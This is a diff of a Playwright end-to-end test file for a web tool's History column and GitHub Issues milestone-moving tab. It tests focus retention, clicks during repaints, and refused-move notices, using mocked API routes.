+  assert.equal(await p.locator('#notices > li').count(), 0, 'and nothing to dismiss, with the ↺ saying it');
   assert.equal(await toggle.getAttribute('aria-pressed'), 'false');
   assert.equal(await p.locator('#queue-history').isVisible(), false, 'minimised, as it was left');
   assert.equal(await p.locator('#queue-body .tab', { hasText: /History/ }).count(), 0, 'and not a tab');
   const before = reads.length;
   const again = p.waitForResponse('**/api/history');
   await p.locator('#term-host textarea').press('Enter');
-  await p.waitForSelector(line, { state: 'detached' });
   await again;
   assert.equal(reads.length, before + 1, 'one read for the prompt sent');
   assert.equal(await p.locator('#queue-history').isVisible(), false, 'read with the column minimised');
@@ -2957,6 +3219,37 @@ test('the History column lists what was sent by day and session, and the last pr
   await p.close();
 });
 
+// The rows are replaced when a read brings a prompt, and a button replaced
+// between the press and the release gets no click.
+test('a click on a History row is not lost to a read that lands during it', { skip }, async () => {
+  const at = Date.now() - 60_000;
+  const prompt = (n) => ({ at: at + n, text: `prompt ${n}`, session: null, where: '' });
+  let answer;
+  const p = await newPage({ history: async (r) => {
+    if (r.request().postDataJSON()?.have !== 'v0') return r.fulfill({ json: { enabled: true, prompts: [prompt(0)], sessions: {}, read: at, skipped: 0, version: 'v0' } });
+    await new Promise((done) => { answer = done; });
+    return r.fulfill({ json: { enabled: true, prompts: [prompt(1), prompt(0)], sessions: {}, read: at, skipped: 0, version: 'v1' } });
+  } });
+  const row = p.locator('#queue-history .item.history', { hasText: 'prompt 0' });
+  await row.waitFor();
+  await noToast(p);
+  await p.evaluate(() => document.querySelector('#queue-history .history-reload').click());
+  await until('the read', () => answer);
+  await row.hover();
+  const box = await row.getByRole('button', { name: 'copy this prompt into your queue' }).boundingBox();
+  await p.mouse.move(box.x + box.width / 2, box.y + box.height / 2);
+  await p.mouse.down();
+  const landed = p.waitForResponse('**/api/history');
+  answer();
+  await landed;
+  await p.waitForTimeout(100);
+  await p.mouse.up();
+  await until('↓ to copy the prompt', async () => await toastText(p) === 'added to your queue: prompt 0');
+  // And what it brought is drawn once the press is over.
+  await p.locator('#queue-history .item.history', { hasText: 'prompt 1' }).waitFor({ timeout: 5000 });
+  await p.close();
+});
+
 // Open is how the page knows the history is wanted, so only then is it read
 // on a timer: every five seconds, in a page that is in view. A read that
 // brings nothing leaves the rows alone; one that brings a prompt draws it as
@@ -2984,6 +3277,9 @@ test('the History column reads again every five seconds while it is open, and ma
   await p.waitForSelector('#queue-history .item.history');
   assert.equal(await p.locator('#queue-history-toggle').getAttribute('aria-pressed'), 'true');
   let n = await settled(1);
+  const first = p.locator('#queue-history .item.history', { hasText: 'prompt 0' });
+  const queueAction = first.getByRole('button', { name: 'copy this prompt into your queue' });
+  await queueAction.focus();
   await p.locator('#queue-history .item.history').evaluate((e) => { e.dataset.kept = 'yes'; });
   await p.clock.fastForward(5000);
   assert.equal(await settled(n + 1), n + 1, 'one read for five seconds');
@@ -2991,10 +3287,23 @@ test('the History column reads again every five seconds while it is open, and ma
   assert.equal(await p.locator('#queue-history .item.history').getAttribute('data-kept'), 'yes', 'an unchanged read rebuilds nothing');
   assert.equal(await p.locator('#queue-history .item.history.new').count(), 0);
   n += 1;
+  // How focus is put back, not only where: a plain focus() would scroll the
+  // column to the row. Two rows never overflow it, so this checks the option.
+  await p.evaluate(() => {
+    const focus = HTMLElement.prototype.focus;
+    window.historyFocusScrolls = [];
+    HTMLElement.prototype.focus = function (options) {
+      if (this.closest('#queue-history')) window.historyFocusScrolls.push(!options?.preventScroll);
+      return focus.call(this, options);
+    };
+  });
   more(1);
   await p.clock.fastForward(5000);
   await p.waitForSelector('#queue-history .item.history.new');
   assert.deepEqual(await p.locator('#queue-history .item.history.new .text').allInnerTexts(), ['prompt 1'], 'only the one that arrived');
+  assert.equal(await queueAction.evaluate((button) => button === document.activeElement), true,
+    'a changed read keeps focus on the same prompt action');
+  assert.deepEqual(await p.evaluate(() => window.historyFocusScrolls), [false], 'without scrolling the column to it');
   // A second prompt a second later, through the read after an Enter, adds to
   // what is tinted: the first keeps the rest of its three seconds.
   more(2);
@@ -3053,6 +3362,36 @@ test('the History column reads again every five seconds while it is open, and ma
   await p.close();
 });
 
+// A read can take away the row the focus is on: the focus stays in the
+// column, on that prompt's day while the day is still listed, else on ⟳.
+test('a History read that takes away the focused row leaves the focus in the column', { skip }, async () => {
+  const at = Date.now() - 60_000;
+  const prompt = (n, when = at + n) => ({ at: when, text: `prompt ${n}`, session: null, where: '' });
+  let listing = { prompts: [prompt(1), prompt(0)], sessions: {}, read: at, skipped: 0, version: 'v0' };
+  const p = await newPage({ clock: true, history: (r) => {
+    const body = r.request().postDataJSON();
+    return r.fulfill({ json: body?.have === listing.version
+      ? { enabled: true, unchanged: true, version: listing.version, read: at }
+      : { enabled: true, ...listing } });
+  } });
+  const rowOf = (n) => p.locator('#queue-history .item.history', { hasText: `prompt ${n}` });
+  const focusedIs = (selector) => p.evaluate((s) => document.activeElement.matches(s), selector);
+  await rowOf(0).waitFor();
+  await rowOf(0).getByRole('button', { name: 'copy this prompt into your queue' }).focus();
+  listing = { ...listing, prompts: [prompt(1)], version: 'v1' };
+  await p.clock.fastForward(5000);
+  await rowOf(0).waitFor({ state: 'detached' });
+  assert.equal(await focusedIs('#queue-history details.day > summary'), true, 'on the day the prompt was in');
+  // Three days back, so today's fold goes with the row.
+  await rowOf(1).getByRole('button', { name: 'copy this prompt into your queue' }).focus();
+  listing = { ...listing, prompts: [prompt(2, at - 3 * 24 * 60 * 60 * 1000)], version: 'v2' };
+  await p.clock.fastForward(5000);
+  await rowOf(1).waitFor({ state: 'detached' });
+  assert.equal(await rowOf(2).count(), 1);
+  assert.equal(await focusedIs('#queue-history .history-reload'), true, 'on ⟳ once the day is gone too');
+  await p.close();
+});
+
 // The read after an Enter cannot join a read already out: that one may have
 // looked at the file before the prompt was written. Here the timer's read is
 // held, answering what the file held when it was asked, and the Enter's read
@@ -3097,42 +3436,6 @@ test('a History read out when an Enter is sent is followed by another', { skip }
   await p.close();
 });
 
-// The notice is for picking a task back up, so it skips the /exit that so
-// often ended the session, and a prompt sent in a worktree under data/, which
-// is another pull request's session and not this pane's.
-test('the last-prompt notice skips /exit and a worktree\'s prompts', { skip }, async () => {
-  const S = '6f1a2b3c-4d5e-4f60-8a9b-0c1d2e3f4a5b';
-  const at = Date.now() - 60_000;
-  const p = await newPage({ history: { prompts: [
-    { at, text: 'sent in a worktree', session: S, where: 'data/wt-1' },
-    { at: at - 1000, text: '/exit', session: S, where: '' },
-    { at: at - 2000, text: '/clear', session: S, where: '' },
-    { at: at - 3000, text: 'the task the session was on', session: S, where: '' },
-  ], sessions: {}, read: at, skipped: 0 } });
-  assert.match(await p.locator('#notices > li[data-kind="last-prompt"] .text').textContent(), /: the task the session was on$/);
-  await p.close();
-});
-
-// A read that lands after a prompt was sent puts nothing up: the Enter came
-// before there was a notice to take down, and one put up now would sit over
-// the session until the next.
-test('the last-prompt notice stays down when a prompt is sent before it is read', { skip }, async () => {
-  let answer;
-  const held = new Promise((res) => { answer = res; });
-  const at = Date.now() - 60_000;
-  const p = await newPage({ history: async (r) => {
-    await held;
-    return r.fulfill({ json: { enabled: true, prompts: [{ at, text: 'an old prompt', session: null, where: '' }], sessions: {}, read: at, skipped: 0 } });
-  } });
-  await p.waitForFunction(() => document.querySelector('#term-host textarea'));
-  await p.locator('#term-host textarea').press('Enter');
-  answer();
-  await p.waitForFunction(() => /^↺ (now|\d+[mhd])$/.test(document.querySelector('#queue-history-toggle')?.textContent ?? ''));
-  await p.waitForTimeout(200);
-  assert.equal(await p.locator('#notices > li[data-kind="last-prompt"]').count(), 0);
-  await p.close();
-});
-
 // The history keeps a paste as its placeholder only, so a row that held one
 // says so after ▶ or ↓, and a row that did not says nothing more.
 test('▶ and ↓ on a history row that held a paste say the paste is missing', { skip }, async () => {
@@ -3146,7 +3449,9 @@ test('▶ and ↓ on a history row that held a paste say the paste is missing', 
     if (r.request().method() === 'PUT') queue = r.request().postDataJSON().items;
     return r.fulfill({ json: queue });
   });
-  await p.waitForSelector('#notices > li[data-kind="last-prompt"]');
+  await p.waitForSelector('#queue-history .item.history');
+  // Set as the socket opens: a ▶ before that types nothing.
+  await p.waitForFunction(() => sessionStorage.getItem('prcoder:pty'));
   const row = (text) => p.locator('#queue-body .item.history', { hasText: text }).locator('.actions button');
   const missing = '#notices > li[data-kind="paste-missing"]';
   await row('no paste').nth(0).click();
@@ -3154,9 +3459,9 @@ test('▶ and ↓ on a history row that held a paste say the paste is missing', 
   assert.equal(await p.locator(missing).count(), 0, 'nothing to say for a prompt without a paste');
   assert.equal(await p.locator('#toast').isHidden(), true);
   await row('fix this').nth(0).click();
-  assert.match(await p.locator(`${missing} .text`).textContent(), /^Typed in, but that prompt held a paste/);
+  assert.match(await p.locator(`${missing} .text`).textContent(), /^Typed in without its pasted text: /);
   await row('fix this').nth(1).click();
-  await p.waitForFunction((sel) => document.querySelector(sel)?.textContent.startsWith('Added to your queue, but'), `${missing} .text`);
+  await p.waitForFunction((sel) => document.querySelector(sel)?.textContent.startsWith('Added to your queue without its pasted text'), `${missing} .text`);
   assert.equal(await p.locator(missing).count(), 1, 'the second replaces the first');
   assert.deepEqual(queue.map((i) => i.text), ['fix this [Pasted text #1 +40 lines]']);
   await p.close();
@@ -4460,7 +4765,7 @@ test('a move in the Issues tab reads the milestone viewer\'s list and the milest
 // The one write the Issues tab makes: a row dragged onto a group, or its
 // milestone picked in the opened row. The route is mocked; the move is the POST
 // it gets and the listing being read again after.
-test('a milestone picked in an opened row is written by Move, and the keyboard follows the row', { skip }, async () => {
+test('a milestone picked in an opened row is written by Move, and the keyboard stays in the group', { skip }, async () => {
   const { fresh } = await issuesPage();
   const moves = [];
   await fresh.route('**/api/issue/milestone', (r) => { moves.push(r.request().postDataJSON()); return r.fulfill({ json: { ok: true } }); });
@@ -4481,47 +4786,365 @@ test('a milestone picked in an opened row is written by Move, and the keyboard f
   assert.equal(await moveBtn('m:1').isDisabled(), true);
   await opened('m:1').selectOption('Needed soon');
   assert.deepEqual(moves, []);
-  // Move writes it once, and focus goes to the select in the group it landed
-  // in, which was folded and is opened for it.
+  // Move writes it once. The row goes to its new group, which stays folded,
+  // and the focus to the line of the one it has left empty.
   await moved(4);
   await moveBtn('m:1').click();
-  await fresh.waitForFunction(() => document.activeElement?.matches?.('[data-group="m:4"] select.milestone[data-move="58"]'));
+  await fresh.waitForSelector('[data-group="m:4"] .item[data-issue="58"]', { state: 'attached' });
+  await fresh.waitForFunction(() => document.activeElement?.matches?.('[data-group="m:1"] > summary'));
   assert.deepEqual(moves, [{ number: 58, milestone: 'Needed soon' }]);
-  assert.equal(await fresh.locator('[data-group="m:4"]').evaluate((d) => d.open), true);
+  assert.equal(await fresh.locator('[data-group="m:4"]').evaluate((d) => d.open), false);
+  await fresh.locator('[data-group="m:4"] summary .count').click();
   assert.equal(await opened('m:4').inputValue(), 'Needed soon');
   // Off a milestone altogether is null.
   await moved(null);
   await opened('m:4').selectOption('');
   await moveBtn('m:4').click();
-  await fresh.waitForFunction(() => document.activeElement?.matches?.('[data-group="m:none"] select.milestone[data-move="58"]'));
+  await fresh.waitForSelector('[data-group="m:none"] .item[data-issue="58"]');
   assert.deepEqual(moves.at(-1), { number: 58, milestone: null });
   // Dropped onto a group's line, the row moves there; a pull request's row is
   // not taken, since it is not an issue (until 2026-10-21 any drop threw).
   // A timeout, so a drop that never reaches the move fails here rather than hanging.
-  let again = fresh.waitForResponse('**/api/issues', { timeout: 5000 });
+  await moved(3);
   assert.equal(await dropRow(fresh, '[data-group="m:3"] summary', ISSUE_DRAG, 58), true);
-  await again;
+  await until('the drop\'s write', () => moves.length === 3);
   assert.deepEqual(moves.at(-1), { number: 58, milestone: 'Not urgent' });
-  assert.equal(moves.length, 3);
   assert.equal(await dropRow(fresh, '[data-group="m:3"] summary', PULL_DRAG, 12), false, 'a pull request is not dropped here');
   assert.equal(moves.length, 3);
   // A listed row has a grip to drag it by.
-  assert.equal(await fresh.locator('[data-group="m:none"] .item[data-issue="58"] .grip').getAttribute('draggable'), 'true');
-  // A refusal is a toast, the select goes back to where the issue still is, and
+  assert.equal(await fresh.locator('[data-group="m:3"] .item[data-issue="58"] .grip').getAttribute('draggable'), 'true');
+  // A refusal is a notice, the select goes back to where the issue still is, and
   // the listing is read again, in case that is what the server and page differ on.
   await fresh.route('**/api/issue/milestone', (r) => r.fulfill({ status: 500, json: { error: '"x" is not an open milestone the Issues tab listed' } }));
-  again = fresh.waitForResponse('**/api/issues');
-  await opened('m:none').selectOption('Not urgent');
-  await moveBtn('m:none').click();
-  await fresh.waitForFunction(() => document.getElementById('toast').textContent.includes('not an open milestone'));
+  await fresh.locator('[data-group="m:3"] summary .count').click();
+  await opened('m:3').selectOption('Needed soon');
+  const again = fresh.waitForResponse('**/api/issues');
+  await moveBtn('m:3').click();
+  await fresh.waitForFunction(() => document.querySelector('#notices > li.bad .text')?.textContent.startsWith('#58 not moved: "x" is not an open milestone'));
   await again;
-  await fresh.waitForFunction(() => document.activeElement?.matches?.('[data-group="m:none"] select.milestone[data-move="58"]'));
-  assert.equal(await opened('m:none').inputValue(), '');
+  await fresh.waitForFunction(() => document.querySelector('[data-group="m:3"] select.milestone[data-move="58"]')?.value === 'Not urgent');
+  assert.equal(await opened('m:3').isDisabled(), false);
+  await fresh.close();
+});
+
+/**
+ * `path` answered by hand: each request waits in `held` until a test answers
+ * it, so a read can be left out, or landed after a write it was sent before.
+ */
+async function holdRoute(p, path) {
+  const held = [];
+  await p.route(path, (r) => new Promise((done) => {
+    held.push(async (json, status = 200) => { await r.fulfill({ status, json }); done(); });
+  }));
+  return held;
+}
+const until = async (what, ok) => {
+  for (let n = 0; n < 100; n++) {
+    if (await ok()) return;
+    await new Promise((r) => setTimeout(r, 50));
+  }
+  assert.fail(`timed out waiting for ${what}`);
+};
+const toastText = (p) => p.locator('#toast').textContent();
+/** `ISSUES` with #`number` on `milestone`, as GitHub lists it after a move. */
+const issuesWith = (number, milestone) => ({ ...ISSUES, issues: ISSUES.issues.map((i) => (i.number === number ? { ...i, milestone } : i)) });
+/** #58's opened row, in v1.0's group, and its Move pressed for `to`. */
+async function moveOpened(p, number, to) {
+  const row = p.locator(`.item[data-issue="${number}"]`);
+  if (await row.locator('.disclose').getAttribute('aria-expanded') !== 'true') await row.locator('.disclose').click();
+  await p.locator(`select.milestone[data-move="${number}"]`).selectOption(to);
+  await p.locator(`.move-to:has(select[data-move="${number}"]) button`).click();
+}
+
+// The listing after a move takes seconds on a large repository, and triage is
+// one move after another: the row goes on GitHub's answer to the write.
+test('an issue moves group once GitHub has the move, without waiting for the listing to be read again', { skip }, async () => {
+  const { fresh } = await issuesPage();
+  const writes = await holdRoute(fresh, '**/api/issue/milestone');
+  const reads = await holdRoute(fresh, '**/api/issues');
+  await fresh.locator('[data-group="m:1"] summary .count').click();
+  await moveOpened(fresh, 58, 'Needed soon');
+  // While the write is out the row is where it was, and says it is moving.
+  const go = fresh.locator('[data-group="m:1"] .move-to button');
+  await until('Moving…', async () => await go.textContent() === 'Moving…');
+  assert.equal(await go.isDisabled(), true);
+  assert.equal(await fresh.locator('[data-group="m:1"] select.milestone').isDisabled(), true);
+  assert.equal(await fresh.locator('[data-group="m:1"] select.milestone').inputValue(), 'Needed soon');
+  await until('the write', () => writes.length === 1);
+  await writes[0]({ ok: true });
+  await fresh.waitForSelector('[data-group="m:4"] .item[data-issue="58"]', { state: 'attached', timeout: 5000 });
+  assert.equal(await toastText(fresh), '#58 moved to Needed soon');
+  assert.equal(await fresh.locator('[data-group="m:1"] .item').count(), 0);
+  await until('the listing to be asked for', () => reads.length === 1);
+  await fresh.close();
+});
+
+// Three issues to triage, so one has a row below it, one a row above, and the
+// last of them only the group's line.
+const TRIAGE = { ...ISSUES, issues: [...ISSUES.issues,
+  ...[150, 151].map((number) => ({ number, title: `Untriaged ${number}`, url: `${REPO}/issues/${number}`, updatedAt: `2026-10-0${number - 145}T00:00:00Z`, body: '', milestone: null, labels: [] }))] };
+const focusOn = (p, sel) => p.waitForFunction((s) => document.activeElement?.matches?.(s), sel, { timeout: 5000 });
+
+test('moving issue after issue stays in the group they are moved from, with the focus on the next', { skip }, async () => {
+  const { fresh } = await issuesPage(TRIAGE);
+  const writes = await holdRoute(fresh, '**/api/issue/milestone');
+  const reads = await holdRoute(fresh, '**/api/issues');
+  await noToast(fresh);
+  const row = (n) => `[data-group="m:none"] .item[data-issue="${n}"]`;
+  const order = await fresh.$$eval('[data-group="m:none"] .item', (els) => els.map((e) => Number(e.dataset.issue)));
+  const [first, second, third] = order;
+  assert.equal(order.length, 3);
+  await moveOpened(fresh, second, 'Needed soon');
+  // At once, with the write still out, so the next can be opened meanwhile.
+  await focusOn(fresh, `${row(third)} .disclose`);
+  // The second move is made before the first has landed. Nothing is below the
+  // last row, and the one above it is on its way out, so the focus goes past it.
+  await moveOpened(fresh, third, 'Not urgent');
+  await focusOn(fresh, `${row(first)} .disclose`);
+  await until('the first write', () => writes.length >= 1);
+  await writes[0]({ ok: true });
+  await fresh.waitForSelector(`[data-group="m:4"]:not([open]) .item[data-issue="${second}"]`, { state: 'attached' });
+  await until('the second write', () => writes.length >= 2);
+  await writes[1]({ ok: true });
+  await fresh.waitForSelector(`[data-group="m:3"]:not([open]) .item[data-issue="${third}"]`, { state: 'attached' });
+  await focusOn(fresh, `${row(first)} .disclose`);
+  // The listing landing behind them leaves the focus where it is.
+  await until('the listing to be asked for', () => reads.length === 1);
+  await reads[0](TRIAGE);
+  await until('the read after the second move', () => reads.length === 2);
+  await reads[1]({ ...TRIAGE, issues: TRIAGE.issues.map((i) => ({ ...i, title: `${i.title}!`, milestone: { [second]: 4, [third]: 3 }[i.number] ?? i.milestone })) });
+  await fresh.waitForFunction((s) => document.querySelector(s)?.textContent.endsWith('!'), `${row(first)} .text`);
+  await focusOn(fresh, `${row(first)} .disclose`);
+  await fresh.close();
+});
+
+// Move is under the body, so pressing it has scrolled past the body, and when
+// that goes with its row the next one is a body's height further up.
+test('the next issue is still in view when a moved one with a long body leaves the list', { skip }, async () => {
+  const many = Array.from({ length: 60 }, (_, n) => ({ number: 200 + n, title: `Untriaged ${200 + n}`, url: `${REPO}/issues/${200 + n}`,
+    updatedAt: '2026-10-01T00:00:00Z', body: n === 30 ? 'A paragraph of it.\n\n'.repeat(80) : '', milestone: null, labels: [] }));
+  const { fresh } = await issuesPage({ ...ISSUES, issues: many, total: 60, listed: 60 });
+  const writes = await holdRoute(fresh, '**/api/issue/milestone');
+  await holdRoute(fresh, '**/api/issues');
+  await noToast(fresh);
+  await moveOpened(fresh, 230, 'Needed soon');
+  const next = await fresh.evaluate(() => document.querySelector('.item[data-issue="230"]').nextElementSibling.nextElementSibling.dataset.issue);
+  const control = `[data-group="m:none"] .item[data-issue="${next}"] .disclose`;
+  await focusOn(fresh, control);
+  // How far down the list's own box it is.
+  const down = () => fresh.evaluate((sel) => document.querySelector(sel).getBoundingClientRect().top - document.getElementById('queue-list').getBoundingClientRect().top, control);
+  const was = await down();
+  await until('the write', () => writes.length === 1);
+  await writes[0]({ ok: true });
+  await fresh.waitForSelector('[data-group="m:4"] .item[data-issue="230"]', { state: 'attached' });
+  await focusOn(fresh, control);
+  assert.ok(Math.abs(await down() - was) < 2, `${was}px down the list, then ${await down()}px`);
+  // Nor does it end up behind the search, which stays at the top of the list: set
+  // where the moved row and its short body, in leaving, would bring it there.
+  await moveOpened(fresh, 240, 'Not urgent');
+  await until('the short one\'s write', () => writes.length === 2);
+  const under = await fresh.evaluate(() => {
+    const row = document.querySelector('.item[data-issue="240"]');
+    const after = row.nextElementSibling.nextElementSibling;
+    const top = (el) => el.getBoundingClientRect().top;
+    const list = document.getElementById('queue-list');
+    list.scrollTop += top(after) - top(list) - (top(after) - top(row) + 8);
+    return after.dataset.issue;
+  });
+  await focusOn(fresh, `.item[data-issue="${under}"] .disclose`);
+  await writes[1]({ ok: true });
+  await fresh.waitForSelector('[data-group="m:3"] .item[data-issue="240"]', { state: 'attached' });
+  const gap = await fresh.evaluate((n) => document.querySelector(`.item[data-issue="${n}"] .disclose`).getBoundingClientRect().top
+    - document.querySelector('#queue-body .pull-controls').getBoundingClientRect().bottom, under);
+  assert.ok(gap >= -1, `${gap}px under the search`);
+  // Scrolled away from, it is not scrolled back to.
+  await moveOpened(fresh, Number(next), 'Not urgent');
+  await until('the third write', () => writes.length === 3);
+  await fresh.evaluate(() => { document.getElementById('queue-list').scrollTop = 0; });
+  await writes[2]({ ok: true });
+  await fresh.waitForSelector(`[data-group="m:3"] .item[data-issue="${next}"]`, { state: 'attached' });
+  assert.equal(await fresh.evaluate(() => document.getElementById('queue-list').scrollTop), 0);
+  await fresh.close();
+});
+
+test('every control on an issue\'s row keeps the focus when a listing lands', { skip }, async () => {
+  const { fresh } = await issuesPage();
+  const row = '.item[data-issue="149"]';
+  let n = 0;
+  await fresh.route('**/api/issues', (r) => { n += 1; return r.fulfill({ json: { ...ISSUES, issues: ISSUES.issues.map((i) => ({ ...i, title: `${i.title} ${n}` })) } }); });
+  for (const control of ['.disclose', '.tag.issue', '.actions button:nth-child(1)', '.actions button:nth-child(2)']) {
+    const before = n;
+    await fresh.evaluate(([s]) => { document.querySelector('#queue-body .issue-reload').click(); document.querySelector(s).focus(); }, [`${row} ${control}`]);
+    await fresh.waitForFunction(([s, t]) => document.querySelector(s).textContent.endsWith(` ${t}`), [`${row} .text`, before + 1]);
+    assert.equal(await fresh.evaluate((s) => document.activeElement === document.querySelector(s), `${row} ${control}`), true, control);
+  }
+  await fresh.close();
+});
+
+// The next move is made while the last is out, so its toast would replace a
+// refusal shown as one before it was read.
+test('a refused move stays said until it is dismissed or made again, whatever the moves after it do', { skip }, async () => {
+  const { fresh } = await issuesPage(TRIAGE);
+  const writes = await holdRoute(fresh, '**/api/issue/milestone');
+  await holdRoute(fresh, '**/api/issues');
+  await noToast(fresh);
+  const said = () => fresh.locator('#notices > li.bad .text').allTextContents();
+  for (const n of [149, 150, 151]) await moveOpened(fresh, n, 'Needed soon');
+  await until('the writes', () => writes.length === 3);
+  await writes[0]({ error: 'no push access' }, 500);
+  await writes[1]({ error: 'no answer' }, 500);
+  await writes[2]({ ok: true });
+  await until('the toast', async () => await toastText(fresh) === '#151 moved to Needed soon');
+  assert.deepEqual((await said()).sort(), ['#149 not moved: no push access', '#150 not moved: no answer']);
+  // Refused again, it is said once; moved, it is no longer true.
+  await noToast(fresh);
+  await moveOpened(fresh, 149, 'Not urgent');
+  await until('the fourth write', () => writes.length === 4);
+  await writes[3]({ error: 'still none' }, 500);
+  await until('the second refusal', async () => (await said()).includes('#149 not moved: still none'));
+  assert.equal((await said()).length, 2);
+  await moveOpened(fresh, 149, 'Not urgent');
+  await until('the fifth write', () => writes.length === 5);
+  await writes[4]({ ok: true });
+  await until('its notice to go', async () => (await said()).length === 1);
+  assert.deepEqual(await said(), ['#150 not moved: no answer']);
+  await fresh.close();
+});
+
+test('focus put elsewhere while an issue\'s move is out is left there', { skip }, async () => {
+  const { fresh } = await issuesPage(TRIAGE);
+  const writes = await holdRoute(fresh, '**/api/issue/milestone');
+  await holdRoute(fresh, '**/api/issues');   // the fixture's listing has no moves in it
+  await noToast(fresh);
+  await moveOpened(fresh, 150, 'Needed soon');
+  await until('the write', () => writes.length === 1);
+  await fresh.locator('#queue-search').focus();
+  await writes[0]({ ok: true });
+  await fresh.waitForSelector('[data-group="m:4"] .item[data-issue="150"]', { state: 'attached' });
+  await focusOn(fresh, '#queue-search');
+  await fresh.close();
+});
+
+test('a listing of the issues asked for before a move does not put the row back when it lands after', { skip }, async () => {
+  const { fresh } = await issuesPage();
+  await fresh.route('**/api/issue/milestone', (r) => r.fulfill({ json: { ok: true } }));
+  const reads = await holdRoute(fresh, '**/api/issues');
+  await fresh.locator('#queue-body .issue-reload').click();
+  await until('the first read', () => reads.length === 1);
+  assert.equal(await dropRow(fresh, '[data-group="m:4"] summary', ISSUE_DRAG, 58), true);
+  await fresh.waitForSelector('[data-group="m:4"] .item[data-issue="58"]', { state: 'attached', timeout: 5000 });
+  await reads[0](ISSUES);
+  await until('the read asked for after the move', () => reads.length === 2);
+  assert.equal(await fresh.locator('[data-group="m:4"] .item[data-issue="58"]').count(), 1, 'the older read has it on v1.0');
+  // The read asked for after the move is GitHub's word, whatever it says.
+  await reads[1](issuesWith(58, 3));
+  await fresh.waitForSelector('[data-group="m:3"] .item[data-issue="58"]', { state: 'attached', timeout: 5000 });
   await fresh.close();
 });
 
 // A toast sits over the pane's foot, and takes a mouse aimed at a row under it.
 const noToast = (p) => p.evaluate(() => { document.getElementById('toast').hidden = true; });
+
+// The repaint a focused select holds back is paid as the focus leaves it, which
+// a press elsewhere is what does: paid there and then, it replaced the button
+// under the pointer before the release, and the click never came.
+test('a click that ends the hold on a repaint of the issues is not lost to it', { skip }, async () => {
+  const { fresh } = await issuesPage();
+  await noToast(fresh);
+  await fresh.locator('[data-group="m:none"] .item .disclose').click();
+  let answer;
+  const answered = new Promise((r) => { answer = r; });
+  await fresh.route('**/api/issues', async (r) => {
+    await answered;
+    return r.fulfill({ json: { ...ISSUES, issues: ISSUES.issues.map((i) => (i.number === 149 ? { ...i, title: 'Renamed' } : i)) } });
+  });
+  const read = fresh.waitForResponse('**/api/issues');
+  await fresh.locator('#queue-body .issue-reload').click();
+  await fresh.locator('select.milestone[data-move="149"]').focus();
+  answer();
+  await read;
+  const title = fresh.locator('[data-group="m:none"] .item .text');
+  await fresh.waitForTimeout(100);
+  assert.equal(await title.textContent(), 'Add a PRs pane', 'held while the select has the focus');
+  const box = await fresh.locator('[data-group="m:none"] .item .disclose').boundingBox();
+  await fresh.mouse.move(box.x + box.width / 2, box.y + box.height / 2);
+  await fresh.mouse.down();
+  await fresh.waitForTimeout(100);   // as long as a hand takes
+  await fresh.mouse.up();
+  await fresh.waitForFunction(() => document.querySelector('[data-group="m:none"] .item .text').textContent === 'Renamed', null, { timeout: 5000 });
+  assert.equal(await fresh.locator('[data-group="m:none"] .item .disclose').getAttribute('aria-expanded'), 'false', 'the click shut the row');
+  await fresh.close();
+});
+
+// A fold is recorded by its toggle event, which comes after the click and, mostly,
+// after the redraw the release lets through. Once for each folded group, since
+// which comes first is the browser's to choose.
+test('a click on a group\'s line that ends the hold on a repaint opens the group', { skip }, async () => {
+  const { fresh } = await issuesPage();
+  await noToast(fresh);
+  await fresh.locator('[data-group="m:none"] .item .disclose').click();
+  const reads = await holdRoute(fresh, '**/api/issues');
+  for (const [n, group] of ['m:2', 'm:1', 'm:4', 'm:3'].entries()) {
+    await fresh.locator('#queue-body .issue-reload').click();
+    await until('the read', () => reads.length === n + 1);
+    await fresh.locator('select.milestone[data-move="149"]').focus();
+    const landed = fresh.waitForResponse('**/api/issues');
+    await reads[n]({ ...ISSUES, issues: ISSUES.issues.map((i) => ({ ...i, title: `${i.title} ${n}` })) });
+    await landed;
+    await fresh.waitForTimeout(100);
+    const line = fresh.locator(`[data-group="${group}"] summary .count`).first();
+    await line.scrollIntoViewIfNeeded();   // or the press lands outside the window
+    const box = await line.boundingBox();
+    await fresh.mouse.move(box.x + box.width / 2, box.y + box.height / 2);
+    await fresh.mouse.down();
+    await fresh.waitForTimeout(50);
+    await fresh.mouse.up();
+    await fresh.waitForFunction((t) => document.querySelector('[data-group="m:none"] .item .text').textContent.endsWith(t), ` ${n}`, { timeout: 5000 });
+    await fresh.waitForTimeout(50);   // for the new <details>' own toggle event
+    assert.equal(await fresh.locator(`[data-group="${group}"]`).evaluate((d) => d.open), true, group);
+  }
+  await fresh.close();
+});
+
+// A native menu takes the release that closes it, so the page never hears the
+// press end. Headless browsers draw no such menu: each press here is one whose
+// release does not come, with what the page does hear of it.
+test('a press whose release a menu takes does not hold the issues\' repaints', { skip }, async () => {
+  const { fresh } = await issuesPage();
+  await noToast(fresh);
+  let n = 0;
+  await fresh.route('**/api/issues', (r) => { n += 1; return r.fulfill({ json: { ...ISSUES, issues: ISSUES.issues.map((i) => ({ ...i, title: `${i.title} ${n}` })) } }); });
+  const title = '[data-group="m:none"] .item .text';
+  const hear = (type, init) => fresh.evaluate(([sel, type, init]) => {
+    const E = type === 'contextmenu' ? MouseEvent : PointerEvent;
+    document.querySelector(sel).dispatchEvent(new E(type, { bubbles: true, cancelable: true, ...init }));
+  }, [title, type, init]);
+  const presses = {
+    'a right-click': ['right', () => {}],
+    'a Ctrl+click on a Mac': ['left', () => hear('contextmenu', { button: 0, ctrlKey: true })],
+    'a press the pointer is back from with nothing down': ['left', () => hear('pointermove', { buttons: 0 })],
+  };
+  for (const [what, [button, then]] of Object.entries(presses)) {
+    const before = n;
+    await fresh.hover(title);
+    await fresh.mouse.down({ button });
+    await then();
+    await fresh.evaluate(() => document.querySelector('#queue-body .issue-reload').click());
+    await until(`the listing to be drawn after ${what}`, async () => (await fresh.locator(title).textContent()).endsWith(` ${before + 1}`));
+    await fresh.mouse.up({ button });
+  }
+  // The middle button does click: it opens a row's #N link in a new tab.
+  await fresh.hover(title);
+  await fresh.mouse.down({ button: 'middle' });
+  const landed = fresh.waitForResponse('**/api/issues');
+  await fresh.evaluate(() => document.querySelector('#queue-body .issue-reload').click());
+  await landed;
+  await fresh.waitForTimeout(100);
+  assert.ok((await fresh.locator(title).textContent()).endsWith(` ${n - 1}`), 'held while the middle button is down');
+  await fresh.mouse.up({ button: 'middle' });
+  await until('the listing to be drawn', async () => (await fresh.locator(title).textContent()).endsWith(` ${n}`));
+  await fresh.close();
+});
 
 // A press on the title selects it, which a draggable row would have made a drag.
 test('an issue row\'s title can be selected with the mouse', { skip }, async () => {
